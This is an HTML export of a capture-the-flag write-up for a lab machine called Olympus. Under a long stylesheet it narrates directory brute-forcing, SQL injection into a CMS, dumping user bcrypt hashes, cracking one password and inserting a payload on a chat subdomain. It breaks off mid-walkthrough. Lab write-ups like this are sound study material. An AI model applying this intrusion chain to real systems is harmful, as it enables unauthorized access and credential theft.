@@ -1,0 +1,738 @@
+<html><head><meta http-equiv="Content-Type" content="text/html; charset=utf-8"/><title>Olympus</title><style>
+/* cspell:disable-file */
+/* webkit printing magic: print all background colors */
+html {
+	-webkit-print-color-adjust: exact;
+}
+* {
+	box-sizing: border-box;
+	-webkit-print-color-adjust: exact;
+}
+
+html,
+body {
+	margin: 0;
+	padding: 0;
+}
+@media only screen {
+	body {
+		margin: 2em auto;
+		max-width: 900px;
+		color: rgb(55, 53, 47);
+	}
+}
+
+body {
+	line-height: 1.5;
+	white-space: pre-wrap;
+}
+
+a,
+a.visited {
+	color: inherit;
+	text-decoration: underline;
+}
+
+.pdf-relative-link-path {
+	font-size: 80%;
+	color: #444;
+}
+
+h1,
+h2,
+h3 {
+	letter-spacing: -0.01em;
+	line-height: 1.2;
+	font-weight: 600;
+	margin-bottom: 0;
+}
+
+.page-title {
+	font-size: 2.5rem;
+	font-weight: 700;
+	margin-top: 0;
+	margin-bottom: 0.75em;
+}
+
+h1 {
+	font-size: 1.875rem;
+	margin-top: 1.875rem;
+}
+
+h2 {
+	font-size: 1.5rem;
+	margin-top: 1.5rem;
+}
+
+h3 {
+	font-size: 1.25rem;
+	margin-top: 1.25rem;
+}
+
+.source {
+	border: 1px solid #ddd;
+	border-radius: 3px;
+	padding: 1.5em;
+	word-break: break-all;
+}
+
+.callout {
+	border-radius: 10px;
+	padding: 1rem;
+}
+
+figure {
+	margin: 1.25em 0;
+	page-break-inside: avoid;
+}
+
+figcaption {
+	opacity: 0.5;
+	font-size: 85%;
+	margin-top: 0.5em;
+}
+
+mark {
+	background-color: transparent;
+}
+
+.indented {
+	padding-left: 1.5em;
+}
+
+hr {
+	background: transparent;
+	display: block;
+	width: 100%;
+	height: 1px;
+	visibility: visible;
+	border: none;
+	border-bottom: 1px solid rgba(55, 53, 47, 0.09);
+}
+
+img {
+	max-width: 100%;
+}
+
+@media only print {
+	img {
+		max-height: 100vh;
+		object-fit: contain;
+	}
+}
+
+@page {
+	margin: 1in;
+}
+
+.collection-content {
+	font-size: 0.875rem;
+}
+
+.collection-content td {
+	white-space: pre-wrap;
+	word-break: break-word;
+}
+
+.column-list {
+	display: flex;
+	justify-content: space-between;
+}
+
+.column {
+	padding: 0 1em;
+}
+
+.column:first-child {
+	padding-left: 0;
+}
+
+.column:last-child {
+	padding-right: 0;
+}
+
+.table_of_contents-item {
+	display: block;
+	font-size: 0.875rem;
+	line-height: 1.3;
+	padding: 0.125rem;
+}
+
+.table_of_contents-indent-1 {
+	margin-left: 1.5rem;
+}
+
+.table_of_contents-indent-2 {
+	margin-left: 3rem;
+}
+
+.table_of_contents-indent-3 {
+	margin-left: 4.5rem;
+}
+
+.table_of_contents-link {
+	text-decoration: none;
+	opacity: 0.7;
+	border-bottom: 1px solid rgba(55, 53, 47, 0.18);
+}
+
+table,
+th,
+td {
+	border: 1px solid rgba(55, 53, 47, 0.09);
+	border-collapse: collapse;
+}
+
+table {
+	border-left: none;
+	border-right: none;
+}
+
+th,
+td {
+	font-weight: normal;
+	padding: 0.25em 0.5em;
+	line-height: 1.5;
+	min-height: 1.5em;
+	text-align: left;
+}
+
+th {
+	color: rgba(55, 53, 47, 0.6);
+}
+
+ol,
+ul {
+	margin: 0;
+	margin-block-start: 0.6em;
+	margin-block-end: 0.6em;
+}
+
+li > ol:first-child,
+li > ul:first-child {
+	margin-block-start: 0.6em;
+}
+
+ul > li {
+	list-style: disc;
+}
+
+ul.to-do-list {
+	padding-inline-start: 0;
+}
+
+ul.to-do-list > li {
+	list-style: none;
+}
+
+.to-do-children-checked {
+	text-decoration: line-through;
+	opacity: 0.375;
+}
+
+ul.toggle > li {
+	list-style: none;
+}
+
+ul {
+	padding-inline-start: 1.7em;
+}
+
+ul > li {
+	padding-left: 0.1em;
+}
+
+ol {
+	padding-inline-start: 1.6em;
+}
+
+ol > li {
+	padding-left: 0.2em;
+}
+
+.mono ol {
+	padding-inline-start: 2em;
+}
+
+.mono ol > li {
+	text-indent: -0.4em;
+}
+
+.toggle {
+	padding-inline-start: 0em;
+	list-style-type: none;
+}
+
+/* Indent toggle children */
+.toggle > li > details {
+	padding-left: 1.7em;
+}
+
+.toggle > li > details > summary {
+	margin-left: -1.1em;
+}
+
+.selected-value {
+	display: inline-block;
+	padding: 0 0.5em;
+	background: rgba(206, 205, 202, 0.5);
+	border-radius: 3px;
+	margin-right: 0.5em;
+	margin-top: 0.3em;
+	margin-bottom: 0.3em;
+	white-space: nowrap;
+}
+
+.collection-title {
+	display: inline-block;
+	margin-right: 1em;
+}
+
+.page-description {
+	margin-bottom: 2em;
+}
+
+.simple-table {
+	margin-top: 1em;
+	font-size: 0.875rem;
+	empty-cells: show;
+}
+.simple-table td {
+	height: 29px;
+	min-width: 120px;
+}
+
+.simple-table th {
+	height: 29px;
+	min-width: 120px;
+}
+
+.simple-table-header-color {
+	background: rgb(247, 246, 243);
+	color: black;
+}
+.simple-table-header {
+	font-weight: 500;
+}
+
+time {
+	opacity: 0.5;
+}
+
+.icon {
+	display: inline-flex;
+	align-items: center;
+	justify-content: center;
+	max-width: 1.2em;
+	max-height: 1.2em;
+	text-decoration: none;
+	vertical-align: text-bottom;
+	margin-right: 0.5em;
+}
+
+img.icon {
+	border-radius: 3px;
+}
+
+.callout img.notion-static-icon {
+	width: 1em;
+	height: 1em;
+}
+
+.callout p {
+	margin: 0;
+}
+
+.callout h1,
+.callout h2,
+.callout h3 {
+	margin: 0 0 0.6rem;
+}
+
+.user-icon {
+	width: 1.5em;
+	height: 1.5em;
+	border-radius: 100%;
+	margin-right: 0.5rem;
+}
+
+.user-icon-inner {
+	font-size: 0.8em;
+}
+
+.text-icon {
+	border: 1px solid #000;
+	text-align: center;
+}
+
+.page-cover-image {
+	display: block;
+	object-fit: cover;
+	width: 100%;
+	max-height: 30vh;
+}
+
+.page-header-icon {
+	font-size: 3rem;
+	margin-bottom: 1rem;
+}
+
+.page-header-icon-with-cover {
+	margin-top: -0.72em;
+	margin-left: 0.07em;
+}
+
+.page-header-icon img {
+	border-radius: 3px;
+}
+
+.link-to-page {
+	margin: 1em 0;
+	padding: 0;
+	border: none;
+	font-weight: 500;
+}
+
+p > .user {
+	opacity: 0.5;
+}
+
+td > .user,
+td > time {
+	white-space: nowrap;
+}
+
+input[type="checkbox"] {
+	transform: scale(1.5);
+	margin-right: 0.6em;
+	vertical-align: middle;
+}
+
+p {
+	margin-top: 0.5em;
+	margin-bottom: 0.5em;
+}
+
+.image {
+	border: none;
+	margin: 1.5em 0;
+	padding: 0;
+	border-radius: 0;
+	text-align: center;
+}
+
+.code,
+code {
+	background: rgba(135, 131, 120, 0.15);
+	border-radius: 3px;
+	padding: 0.2em 0.4em;
+	border-radius: 3px;
+	font-size: 85%;
+	tab-size: 2;
+}
+
+code {
+	color: #eb5757;
+}
+
+.code {
+	padding: 1.5em 1em;
+}
+
+.code-wrap {
+	white-space: pre-wrap;
+	word-break: break-all;
+}
+
+.code > code {
+	background: none;
+	padding: 0;
+	font-size: 100%;
+	color: inherit;
+}
+
+blockquote {
+	font-size: 1em;
+	margin: 1em 0;
+	padding-left: 1em;
+	border-left: 3px solid rgb(55, 53, 47);
+}
+
+blockquote.quote-large {
+	font-size: 1.25em;
+}
+
+.bookmark {
+	text-decoration: none;
+	max-height: 8em;
+	padding: 0;
+	display: flex;
+	width: 100%;
+	align-items: stretch;
+}
+
+.bookmark-title {
+	font-size: 0.85em;
+	overflow: hidden;
+	text-overflow: ellipsis;
+	height: 1.75em;
+	white-space: nowrap;
+}
+
+.bookmark-text {
+	display: flex;
+	flex-direction: column;
+}
+
+.bookmark-info {
+	flex: 4 1 180px;
+	padding: 12px 14px 14px;
+	display: flex;
+	flex-direction: column;
+	justify-content: space-between;
+}
+
+.bookmark-image {
+	width: 33%;
+	flex: 1 1 180px;
+	display: block;
+	position: relative;
+	object-fit: cover;
+	border-radius: 1px;
+}
+
+.bookmark-description {
+	color: rgba(55, 53, 47, 0.6);
+	font-size: 0.75em;
+	overflow: hidden;
+	max-height: 4.5em;
+	word-break: break-word;
+}
+
+.bookmark-href {
+	font-size: 0.75em;
+	margin-top: 0.25em;
+}
+
+.sans { font-family: ui-sans-serif, -apple-system, BlinkMacSystemFont, "Segoe UI Variable Display", "Segoe UI", Helvetica, "Apple Color Emoji", Arial, sans-serif, "Segoe UI Emoji", "Segoe UI Symbol"; }
+.code { font-family: "SFMono-Regular", Menlo, Consolas, "PT Mono", "Liberation Mono", Courier, monospace; }
+.serif { font-family: Lyon-Text, Georgia, ui-serif, serif; }
+.mono { font-family: iawriter-mono, Nitti, Menlo, Courier, monospace; }
+.pdf .sans { font-family: Inter, ui-sans-serif, -apple-system, BlinkMacSystemFont, "Segoe UI Variable Display", "Segoe UI", Helvetica, "Apple Color Emoji", Arial, sans-serif, "Segoe UI Emoji", "Segoe UI Symbol", 'Twemoji', 'Noto Color Emoji', 'Noto Sans CJK JP'; }
+.pdf:lang(zh-CN) .sans { font-family: Inter, ui-sans-serif, -apple-system, BlinkMacSystemFont, "Segoe UI Variable Display", "Segoe UI", Helvetica, "Apple Color Emoji", Arial, sans-serif, "Segoe UI Emoji", "Segoe UI Symbol", 'Twemoji', 'Noto Color Emoji', 'Noto Sans CJK SC'; }
+.pdf:lang(zh-TW) .sans { font-family: Inter, ui-sans-serif, -apple-system, BlinkMacSystemFont, "Segoe UI Variable Display", "Segoe UI", Helvetica, "Apple Color Emoji", Arial, sans-serif, "Segoe UI Emoji", "Segoe UI Symbol", 'Twemoji', 'Noto Color Emoji', 'Noto Sans CJK TC'; }
+.pdf:lang(ko-KR) .sans { font-family: Inter, ui-sans-serif, -apple-system, BlinkMacSystemFont, "Segoe UI Variable Display", "Segoe UI", Helvetica, "Apple Color Emoji", Arial, sans-serif, "Segoe UI Emoji", "Segoe UI Symbol", 'Twemoji', 'Noto Color Emoji', 'Noto Sans CJK KR'; }
+.pdf .code { font-family: Source Code Pro, "SFMono-Regular", Menlo, Consolas, "PT Mono", "Liberation Mono", Courier, monospace, 'Twemoji', 'Noto Color Emoji', 'Noto Sans Mono CJK JP'; }
+.pdf:lang(zh-CN) .code { font-family: Source Code Pro, "SFMono-Regular", Menlo, Consolas, "PT Mono", "Liberation Mono", Courier, monospace, 'Twemoji', 'Noto Color Emoji', 'Noto Sans Mono CJK SC'; }
+.pdf:lang(zh-TW) .code { font-family: Source Code Pro, "SFMono-Regular", Menlo, Consolas, "PT Mono", "Liberation Mono", Courier, monospace, 'Twemoji', 'Noto Color Emoji', 'Noto Sans Mono CJK TC'; }
+.pdf:lang(ko-KR) .code { font-family: Source Code Pro, "SFMono-Regular", Menlo, Consolas, "PT Mono", "Liberation Mono", Courier, monospace, 'Twemoji', 'Noto Color Emoji', 'Noto Sans Mono CJK KR'; }
+.pdf .serif { font-family: PT Serif, Lyon-Text, Georgia, ui-serif, serif, 'Twemoji', 'Noto Color Emoji', 'Noto Serif CJK JP'; }
+.pdf:lang(zh-CN) .serif { font-family: PT Serif, Lyon-Text, Georgia, ui-serif, serif, 'Twemoji', 'Noto Color Emoji', 'Noto Serif CJK SC'; }
+.pdf:lang(zh-TW) .serif { font-family: PT Serif, Lyon-Text, Georgia, ui-serif, serif, 'Twemoji', 'Noto Color Emoji', 'Noto Serif CJK TC'; }
+.pdf:lang(ko-KR) .serif { font-family: PT Serif, Lyon-Text, Georgia, ui-serif, serif, 'Twemoji', 'Noto Color Emoji', 'Noto Serif CJK KR'; }
+.pdf .mono { font-family: PT Mono, iawriter-mono, Nitti, Menlo, Courier, monospace, 'Twemoji', 'Noto Color Emoji', 'Noto Sans Mono CJK JP'; }
+.pdf:lang(zh-CN) .mono { font-family: PT Mono, iawriter-mono, Nitti, Menlo, Courier, monospace, 'Twemoji', 'Noto Color Emoji', 'Noto Sans Mono CJK SC'; }
+.pdf:lang(zh-TW) .mono { font-family: PT Mono, iawriter-mono, Nitti, Menlo, Courier, monospace, 'Twemoji', 'Noto Color Emoji', 'Noto Sans Mono CJK TC'; }
+.pdf:lang(ko-KR) .mono { font-family: PT Mono, iawriter-mono, Nitti, Menlo, Courier, monospace, 'Twemoji', 'Noto Color Emoji', 'Noto Sans Mono CJK KR'; }
+.highlight-default {
+	color: rgba(44, 44, 43, 1);
+}
+.highlight-gray {
+	color: rgba(125, 122, 117, 1);
+	fill: rgba(125, 122, 117, 1);
+}
+.highlight-brown {
+	color: rgba(159, 118, 90, 1);
+	fill: rgba(159, 118, 90, 1);
+}
+.highlight-orange {
+	color: rgba(210, 123, 45, 1);
+	fill: rgba(210, 123, 45, 1);
+}
+.highlight-yellow {
+	color: rgba(203, 148, 52, 1);
+	fill: rgba(203, 148, 52, 1);
+}
+.highlight-teal {
+	color: rgba(80, 148, 110, 1);
+	fill: rgba(80, 148, 110, 1);
+}
+.highlight-blue {
+	color: rgba(56, 125, 201, 1);
+	fill: rgba(56, 125, 201, 1);
+}
+.highlight-purple {
+	color: rgba(154, 107, 180, 1);
+	fill: rgba(154, 107, 180, 1);
+}
+.highlight-pink {
+	color: rgba(193, 76, 138, 1);
+	fill: rgba(193, 76, 138, 1);
+}
+.highlight-red {
+	color: rgba(207, 81, 72, 1);
+	fill: rgba(207, 81, 72, 1);
+}
+.highlight-default_background {
+	color: rgba(44, 44, 43, 1);
+}
+.highlight-gray_background {
+	background: rgba(42, 28, 0, 0.07);
+}
+.highlight-brown_background {
+	background: rgba(139, 46, 0, 0.086);
+}
+.highlight-orange_background {
+	background: rgba(224, 101, 1, 0.129);
+}
+.highlight-yellow_background {
+	background: rgba(211, 168, 0, 0.137);
+}
+.highlight-teal_background {
+	background: rgba(0, 100, 45, 0.09);
+}
+.highlight-blue_background {
+	background: rgba(0, 124, 215, 0.094);
+}
+.highlight-purple_background {
+	background: rgba(102, 0, 178, 0.078);
+}
+.highlight-pink_background {
+	background: rgba(197, 0, 93, 0.086);
+}
+.highlight-red_background {
+	background: rgba(223, 22, 0, 0.094);
+}
+.block-color-default {
+	color: inherit;
+	fill: inherit;
+}
+.block-color-gray {
+	color: rgba(125, 122, 117, 1);
+	fill: rgba(125, 122, 117, 1);
+}
+.block-color-brown {
+	color: rgba(159, 118, 90, 1);
+	fill: rgba(159, 118, 90, 1);
+}
+.block-color-orange {
+	color: rgba(210, 123, 45, 1);
+	fill: rgba(210, 123, 45, 1);
+}
+.block-color-yellow {
+	color: rgba(203, 148, 52, 1);
+	fill: rgba(203, 148, 52, 1);
+}
+.block-color-teal {
+	color: rgba(80, 148, 110, 1);
+	fill: rgba(80, 148, 110, 1);
+}
+.block-color-blue {
+	color: rgba(56, 125, 201, 1);
+	fill: rgba(56, 125, 201, 1);
+}
+.block-color-purple {
+	color: rgba(154, 107, 180, 1);
+	fill: rgba(154, 107, 180, 1);
+}
+.block-color-pink {
+	color: rgba(193, 76, 138, 1);
+	fill: rgba(193, 76, 138, 1);
+}
+.block-color-red {
+	color: rgba(207, 81, 72, 1);
+	fill: rgba(207, 81, 72, 1);
+}
+.block-color-default_background {
+	color: inherit;
+	fill: inherit;
+}
+.block-color-gray_background {
+	background: rgba(240, 239, 237, 1);
+}
+.block-color-brown_background {
+	background: rgba(245, 237, 233, 1);
+}
+.block-color-orange_background {
+	background: rgba(251, 235, 222, 1);
+}
+.block-color-yellow_background {
+	background: rgba(249, 243, 220, 1);
+}
+.block-color-teal_background {
+	background: rgba(232, 241, 236, 1);
+}
+.block-color-blue_background {
+	background: rgba(229, 242, 252, 1);
+}
+.block-color-purple_background {
+	background: rgba(243, 235, 249, 1);
+}
+.block-color-pink_background {
+	background: rgba(250, 233, 241, 1);
+}
+.block-color-red_background {
+	background: rgba(252, 233, 231, 1);
+}
+.select-value-color-default { background-color: rgba(42, 28, 0, 0.07); }
+.select-value-color-gray { background-color: rgba(28, 19, 1, 0.11); }
+.select-value-color-brown { background-color: rgba(127, 51, 0, 0.156); }
+.select-value-color-orange { background-color: rgba(196, 88, 0, 0.203); }
+.select-value-color-yellow { background-color: rgba(209, 156, 0, 0.282); }
+.select-value-color-green { background-color: rgba(0, 96, 38, 0.156); }
+.select-value-color-blue { background-color: rgba(0, 118, 217, 0.203); }
+.select-value-color-purple { background-color: rgba(92, 0, 163, 0.141); }
+.select-value-color-pink { background-color: rgba(183, 0, 78, 0.152); }
+.select-value-color-red { background-color: rgba(206, 24, 0, 0.164); }
+
+.checkbox {
+	display: inline-flex;
+	vertical-align: text-bottom;
+	width: 16;
+	height: 16;
+	background-size: 16px;
+	margin-left: 2px;
+	margin-right: 5px;
+}
+
+.checkbox-on {
+	background-image: url("data:image/svg+xml;charset=UTF-8,%3Csvg%20width%3D%2216%22%20height%3D%2216%22%20viewBox%3D%220%200%2016%2016%22%20fill%3D%22none%22%20xmlns%3D%22http%3A%2F%2Fwww.w3.org%2F2000%2Fsvg%22%3E%0A%3Crect%20width%3D%2216%22%20height%3D%2216%22%20fill%3D%22%2358A9D7%22%2F%3E%0A%3Cpath%20d%3D%22M6.71429%2012.2852L14%204.9995L12.7143%203.71436L6.71429%209.71378L3.28571%206.2831L2%207.57092L6.71429%2012.2852Z%22%20fill%3D%22white%22%2F%3E%0A%3C%2Fsvg%3E");
+}
+
+.checkbox-off {
+	background-image: url("data:image/svg+xml;charset=UTF-8,%3Csvg%20width%3D%2216%22%20height%3D%2216%22%20viewBox%3D%220%200%2016%2016%22%20fill%3D%22none%22%20xmlns%3D%22http%3A%2F%2Fwww.w3.org%2F2000%2Fsvg%22%3E%0A%3Crect%20x%3D%220.75%22%20y%3D%220.75%22%20width%3D%2214.5%22%20height%3D%2214.5%22%20fill%3D%22white%22%20stroke%3D%22%2336352F%22%20stroke-width%3D%221.5%22%2F%3E%0A%3C%2Fsvg%3E");
+}
+	
+</style></head><body><article id="1cbe7660-b64c-80cd-b616-f65eee89b049" class="page sans"><header><h1 class="page-title">Olympus</h1><p class="page-description"></p></header><div class="page-body"><figure id="1cbe7660-b64c-804c-a9fa-ce22a319099f" class="image"><a href="Olympus/image.png"><img style="width:709.9948120117188px" src="Olympus/image.png"/></a></figure><p id="1cbe7660-b64c-8052-84bc-e01b8f9a8f8c" class="">
+</p><p id="1cbe7660-b64c-8023-8d9c-dd0ca0b7c79a" class="">
+</p><figure id="1cbe7660-b64c-80ab-b80f-c82565df48c2" class="image"><a href="Olympus/image%201.png"><img style="width:709.9829711914062px" src="Olympus/image%201.png"/></a></figure><p id="1cbe7660-b64c-80f1-8341-e66f2f063278" class="">
+</p><p id="1cbe7660-b64c-80ca-beec-d8cdc7d5e02c" class="">
+</p><p id="1cbe7660-b64c-80d1-9329-c9d308d60bcf" class="">
+</p><p id="1cbe7660-b64c-8073-8f89-e57e5561ba69" class="">
+</p><figure id="1cbe7660-b64c-80ce-87fa-f13b47a2a903" class="image"><a href="Olympus/image%202.png"><img style="width:709.9829711914062px" src="Olympus/image%202.png"/></a></figure><p id="1cbe7660-b64c-80de-9561-f643f7b324fc" class="">when I try to access it’s web it shows above but port 80 is available</p><p id="1cbe7660-b64c-8022-9ff4-e0f984407bd3" class="">
+</p><figure id="1cbe7660-b64c-80e1-9c37-d27f0658af26" class="image"><a href="Olympus/image%203.png"><img style="width:649.9688110351562px" src="Olympus/image%203.png"/></a></figure><p id="1cbe7660-b64c-80d9-a022-f93a90cbd098" class="">
+</p><figure id="1cbe7660-b64c-80b6-8977-ea5ae048a91d" class="image"><a href="Olympus/image%204.png"><img style="width:709.9948120117188px" src="Olympus/image%204.png"/></a></figure><p id="1cbe7660-b64c-80df-b172-f42de67b5c61" class="">I have read the source code too but doesn’t found anything interesting </p><figure id="1cde7660-b64c-8062-9fb4-d80c24da9cce" class="image"><a href="Olympus/2025-04-07_05-39.jpg"><img style="width:709.9829711914062px" src="Olympus/2025-04-07_05-39.jpg"/></a></figure><p id="1cde7660-b64c-803c-b39d-e71c15eaae0b" class="">here this is the result of the bruteforcing directory let’s visit the admin page now </p><figure id="1cde7660-b64c-8010-9ea2-cdbb757504f0" class="image"><a href="Olympus/2025-04-07_05-40.jpg"><img style="width:709.9829711914062px" src="Olympus/2025-04-07_05-40.jpg"/></a></figure><p id="1cde7660-b64c-80a5-81da-c75c977154df" class="">I don’t find anything interesting here </p><figure id="1cee7660-b64c-8016-8c7d-d4919a90956f" class="image"><a href="Olympus/2025-04-07_05-50.jpg"><img style="width:709.9829711914062px" src="Olympus/2025-04-07_05-50.jpg"/></a></figure><p id="1cee7660-b64c-80fe-8ff5-fe96b3fe8604" class="">since it’s using the cms lets check if it is vulnerable to sql injection which is basicially version 1 is vulnerable to spl injection</p><figure id="1cee7660-b64c-800b-86ba-f43466667501" class="image"><a href="Olympus/image%205.png"><img style="width:709.9829711914062px" src="Olympus/image%205.png"/></a></figure><p id="1cee7660-b64c-8045-b1c6-c709875544f1" class="">As i expected the web is vulnerable to sql injection</p><p id="1cee7660-b64c-8083-97d3-f3e1a215bf02" class="">
+</p><p id="1cee7660-b64c-80ab-a2d0-c0c027898da8" class="">now it’s time to exploit this </p><figure id="1cee7660-b64c-804d-9f4d-efb450b20c2a" class="image"><a href="Olympus/2025-04-07_05-59.jpg"><img style="width:709.9591674804688px" src="Olympus/2025-04-07_05-59.jpg"/></a></figure><figure id="1cee7660-b64c-80c1-9327-d36df3dd8830" class="image"><a href="Olympus/2025-04-07_06-00.jpg"><img style="width:709.9829711914062px" src="Olympus/2025-04-07_06-00.jpg"/></a></figure><p id="1cee7660-b64c-80f8-9c18-f0e9ff611894" class="">
+</p><p id="1cee7660-b64c-809a-9668-e2a2f4dc601f" class="">i have found the database </p><figure id="1cee7660-b64c-801c-9ce4-f5aa511e8e06" class="image"><a href="Olympus/2025-04-07_06-00_1.jpg"><img style="width:709.9591674804688px" src="Olympus/2025-04-07_06-00_1.jpg"/></a></figure><p id="1cee7660-b64c-80d9-ba74-f11f4813da72" class="">
+</p><p id="1cee7660-b64c-8035-844f-d764302f853b" class="">lets dump olympus </p><figure id="1cee7660-b64c-807c-848b-e5d7285456fd" class="image"><a href="Olympus/2025-04-07_06-03.jpg"><img style="width:709.9591674804688px" src="Olympus/2025-04-07_06-03.jpg"/></a></figure><p id="1cee7660-b64c-8081-9952-db117d14ff5c" class="">I have found some interesting information there</p><figure id="1cee7660-b64c-802a-92fd-e805a7f45619" class="image"><a href="Olympus/2025-04-07_06-04.jpg"><img style="width:709.9354248046875px" src="Olympus/2025-04-07_06-04.jpg"/></a></figure><p id="1cee7660-b64c-805e-bed2-cb5c546c627c" class="">
+</p><p id="1cee7660-b64c-8083-a4f8-e20b98076564" class="">I guess it’s our first flag there </p><figure id="1cee7660-b64c-8047-8fe9-d9246f4da21a" class="image"><a href="Olympus/2025-04-07_06-05_1.jpg"><img style="width:709.9710693359375px" src="Olympus/2025-04-07_06-05_1.jpg"/></a></figure><p id="1cee7660-b64c-8023-a681-dfad3e57e3a7" class="">
+</p><p id="1cee7660-b64c-80d9-b761-e3172ed8f8af" class="">the another interesting thing after flag is this </p><figure id="1cee7660-b64c-803e-a920-d6c691df4613" class="image"><a href="Olympus/2025-04-07_06-06.jpg"><img style="width:709.9710693359375px" src="Olympus/2025-04-07_06-06.jpg"/></a></figure><p id="1cee7660-b64c-80fc-a612-f35b8f1c8add" class="">
+</p><hr id="1cee7660-b64c-8056-b561-ed267af88061"/><p id="1cee7660-b64c-80e8-9d6d-f17ea20b2679" class=""><strong>👤 User: prometheus</strong></p><ul id="1cee7660-b64c-8096-9cf6-d6351daf60e1" class="bulleted-list"><li style="list-style-type:disc"><strong>Username:</strong> prometheus</li></ul><ul id="1cee7660-b64c-8052-bef6-de97e04f5070" class="bulleted-list"><li style="list-style-type:disc"><strong>Email:</strong> prometheus@olympus.thm</li></ul><ul id="1cee7660-b64c-80fe-9afa-ed32bcf5668d" class="bulleted-list"><li style="list-style-type:disc"><strong>Password Hash:</strong> <code>$2y$10$YC6uoMwK9VpB5QL513vfLu1RV2sgBf01c0lzPHcz1qK2EArDvnj3C</code></li></ul><ul id="1cee7660-b64c-80d0-80e3-fbfaecf44f2d" class="bulleted-list"><li style="list-style-type:disc"><strong>First Name:</strong> prometheus</li></ul><hr id="1cee7660-b64c-8082-83a4-cb94f2073f03"/><p id="1cee7660-b64c-80a8-9bd9-e0e01397e744" class=""><strong>👤 User: root</strong></p><ul id="1cee7660-b64c-800d-a803-e16722ebbcd8" class="bulleted-list"><li style="list-style-type:disc"><strong>Username:</strong> root</li></ul><ul id="1cee7660-b64c-8081-8113-e862d2ac72a4" class="bulleted-list"><li style="list-style-type:disc"><strong>Email:</strong> root@chat.olympus.thm</li></ul><ul id="1cee7660-b64c-8086-a13f-e86e8ae0520d" class="bulleted-list"><li style="list-style-type:disc"><strong>Password Hash:</strong> <code>$2y$10$lcs4XWc5yjVNsMb4CUBGJevEkIuWdZN3rsuKWHCc.FGtapBAfW.mK</code></li></ul><ul id="1cee7660-b64c-80b2-8fe1-e6b518369bec" class="bulleted-list"><li style="list-style-type:disc"><strong>First Name:</strong> root</li></ul><hr id="1cee7660-b64c-8098-a06e-d633882ab27e"/><p id="1cee7660-b64c-80ba-944d-fdd032e1eadc" class=""><strong>👤 User: zeus</strong></p><ul id="1cee7660-b64c-809f-a8a1-f7d092efd5df" class="bulleted-list"><li style="list-style-type:disc"><strong>Username:</strong> zeus</li></ul><ul id="1cee7660-b64c-805d-8e4d-c03f2f31214d" class="bulleted-list"><li style="list-style-type:disc"><strong>Email:</strong> zeus@chat.olympus.thm</li></ul><ul id="1cee7660-b64c-80f6-b4b5-ca6930e39dfe" class="bulleted-list"><li style="list-style-type:disc"><strong>Password Hash:</strong> <code>$2y$10$cpJKDXh2wlAI5KlCsUaLCOnf0g5fiG0QSUS53zp/r0HMtaj6rT4lC</code></li></ul><ul id="1cee7660-b64c-80c7-9645-f90741133321" class="bulleted-list"><li style="list-style-type:disc"><strong>First Name:</strong> zeus</li></ul><p id="1cee7660-b64c-80c6-acce-e45cdd3d674d" class="">
+</p><p id="1cee7660-b64c-80fd-be21-fe362d1e400a" class="">These are the information we can abuse let’s try to crack those hashes</p><figure id="1cee7660-b64c-80f5-b46b-ff7fcca75b7c" class="image"><a href="Olympus/2025-04-07_06-16.jpg"><img style="width:709.9829711914062px" src="Olympus/2025-04-07_06-16.jpg"/></a></figure><p id="1cee7660-b64c-80bb-8a3c-e4af25de3d8c" class="">
+</p><p id="1cee7660-b64c-807f-93ae-dde92f86ef72" class="">damn it’s the bcrypt hashes and it’s bLowfish</p><p id="1cee7660-b64c-8058-9b9f-d94cd43739a5" class="">let’s submit those hashes and let’s try to crack it</p><figure id="1cee7660-b64c-8074-bc00-e73d3fef0a20" class="image"><a href="Olympus/2025-04-07_06-43.jpg"><img style="width:709.9591674804688px" src="Olympus/2025-04-07_06-43.jpg"/></a></figure><p id="1cee7660-b64c-8091-b6a8-fb817d435edf" class="">
+</p><p id="1cee7660-b64c-80bc-bc98-c41ace72cc50" class="">I am unable to crack remaining hashes</p><p id="1cee7660-b64c-80e6-a562-d6eb353fe06a" class="">promethus: summertime</p><p id="1cee7660-b64c-80f2-91e9-c3a8f9cc6340" class="">root: </p><p id="1cee7660-b64c-8017-9a98-c778c697e827" class="">zeus:</p><p id="1cee7660-b64c-8095-9581-e59c746a4e85" class="">
+</p><p id="1cee7660-b64c-8032-8b6a-d34e8abcde96" class="">One thing we have to notice his in the root and another’s email we found that there is subdomain of olympus which is chat.olumpus.thm like see in root emails: root@chat.olympus.thm</p><p id="1cee7660-b64c-804a-ba45-ddb0ee8c04cc" class="">so I edited it for the etc hosts and see there </p><p id="1cee7660-b64c-80fd-8a73-ee9a1d329bc6" class="">but i am unable to redirect there </p><figure id="1cee7660-b64c-800a-8241-fb766b70a630" class="image"><a href="Olympus/2025-04-07_06-36.jpg"><img style="width:709.9829711914062px" src="Olympus/2025-04-07_06-36.jpg"/></a></figure><p id="1cee7660-b64c-8050-8fdf-f9797b1d8a9d" class="">oops i mave mistaken ip in /etc/hosts </p><p id="1cee7660-b64c-8040-9d1e-e87e0dfd7abd" class="">
+</p><figure id="1cee7660-b64c-8042-b786-f92a2a18b7f9" class="image"><a href="Olympus/2025-04-07_06-53.jpg"><img style="width:709.9829711914062px" src="Olympus/2025-04-07_06-53.jpg"/></a></figure><p id="1cee7660-b64c-8043-a2d1-fa1f8da852e5" class="">
+</p><p id="1cee7660-b64c-805d-aedf-d7b99980abaa" class="">I am able to access it boom</p><figure id="1cee7660-b64c-8039-9a2a-f719a836d084" class="image"><a href="Olympus/2025-04-07_06-55.jpg"><img style="width:709.9710693359375px" src="Olympus/2025-04-07_06-55.jpg"/></a></figure><p id="1cee7660-b64c-8055-abf0-efb46a2f1d58" class="">I found this page and there is our chance to insert payload </p><p id="1cee7660-b64c-8061-8b2f-cb19a4e9ce84" class="">
+</p><figure id="1cee7660-b64c-8095-8867-d0bd24bea4c7" class="image"><a href="Olympus/2025-04-07_06-58.jpg"><img style="width:709.9948120117188px" src="Olympus/2025-04-07_06-58.jpg"/></a></figure><p id="1cee7660-b64c-80c2-b551-f46e81341af0" class="">our payload has inserted</p><figure id="1cee7660-b64c-80da-afa1-eb185bf27f8b" class="image"><a href="Olympus/2025-04-07_07-00.jpg"><img style="width:709.9710693359375px" src="Olympus/2025-04-07_07-00.jpg"/></a></figure><p id="1cee7660-b64c-80a1-9575-e86c703dba3a" class="">when i brute force i found there is upload so let’s grab it</p><figure id="1cee7660-b64c-800a-b141-c5df05274f15" class="image"><a href="Olympus/2025-04-07_07-05.jpg"><img style="width:709.9829711914062px" src="Olympus/2025-04-07_07-05.jpg"/></a></figure><p id="1cee7660-b64c-8087-8f1d-ecb4e72ca80a" class="">lol it’s empty</p><figure id="1cee7660-b64c-803b-aa9e-f511272f1f1a" class="image"><a 